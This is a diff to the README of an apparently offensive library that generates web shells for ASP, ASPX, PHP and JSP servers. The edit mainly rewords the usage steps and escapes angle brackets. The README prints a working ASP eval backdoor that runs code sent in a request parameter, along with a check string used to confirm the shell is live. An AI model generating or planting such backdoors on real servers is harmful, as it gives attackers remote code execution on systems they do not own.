@@ -11,16 +11,20 @@ To generate a new shell, you need to import the library first. The following is 
 ('<%eval request("26VXKVZPHplzblhZ")%>', 'Response.Write(Replace("<T>","T","26VXKVZPHplzblhZ"))', '<26VXKVZPHplzblhZ>')
 ```
 
+- generate a asp shell, please run `ws.asp()`.  
+- generate a aspx shell, please run `ws.aspx()`.  
+- generate a php shell, please run `ws.php()`.  
+- generate a jsp shell, please run `ws.jsp()`. 
+
+**ws.asp()** can return three items, (backdoor, flag_code, flag_match)
+
 > **backdoor**, **flag_code**, **flag_match** = ws.asp()
 
 - **backdoor** = '<%eval request("26VXKVZPHplzblhZ")%>'  
-- **flag_code** = 'Response.Write(Replace("<T>","T","26VXKVZPHplzblhZ"))'  
-- **flag_match** = '<26VXKVZPHplzblhZ>'  
+- **flag_code** = 'Response.Write(Replace("\<T\>","T","26VXKVZPHplzblhZ"))'  
+- **flag_match** = '\<26VXKVZPHplzblhZ\>'  
 
-If a asp shell, please run `ws.asp()`.  
-If a aspx shell, please run `ws.aspx()`.  
-If a php shell, please run `ws.php()`.  
-If a jsp shell, please run `ws.jsp()`.  
+ 
 
 ## How to check if a shell is available or not ?
 
